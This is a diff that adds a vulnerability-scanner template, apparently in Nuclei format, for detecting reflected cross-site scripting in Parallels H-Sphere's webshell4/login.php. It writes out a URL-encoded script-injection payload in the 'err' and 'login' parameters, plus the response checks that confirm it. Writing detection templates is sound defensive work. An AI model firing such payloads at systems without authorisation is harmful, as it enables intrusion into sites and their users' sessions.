@@ -1,0 +1,30 @@
+id: parallels-hsphere-xss
+info:
+  name: Parallels H-Sphere - Cross-Site Scripting
+  severity: high
+  tags:
+  - hsphere
+  - xss
+  - edb
+  - parallels
+  - vuln
+requests:
+- method: GET
+  path:
+  - '{{BaseURL}}/webshell4/login.php?err=%22%3E%3Cscript%3Ealert%28document.domain%29%3C%2Fscript%3E'
+  - '{{BaseURL}}/webshell4/login.php?login=%22%3E%3Cscript%3Ealert%28document.domain%29%3C%2Fscript%3E'
+  matchers-condition: and
+  matchers:
+  - type: word
+    part: body
+    condition: or
+    words:
+    - value="\"><script>alert(document.domain)</script>
+  - type: word
+    part: header
+    condition: or
+    words:
+    - text/html
+  - type: status
+    status:
+    - 200
